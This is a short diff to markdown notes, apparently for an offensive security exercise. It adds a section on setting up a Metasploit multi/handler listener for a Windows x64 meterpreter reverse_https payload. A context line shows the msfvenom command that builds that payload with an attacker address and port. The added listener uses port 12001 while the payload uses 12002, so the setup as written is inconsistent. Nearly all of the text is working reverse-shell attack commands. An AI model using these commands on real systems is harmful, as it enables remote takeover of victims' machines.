@@ -27,3 +27,19 @@ msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12002 -
 
 ```
 
+<h3> Setting up listener </h3>
+
+<img width="907" height="380" alt="image" src="https://github.com/user-attachments/assets/50ebd82c-993b-4e3e-9ceb-b4705b0a7b19" />
+
+```
+shell
+
+msfconsole
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_https
+set LHOST 10.0.17.34
+set LPORT 12001
+run
+
+```
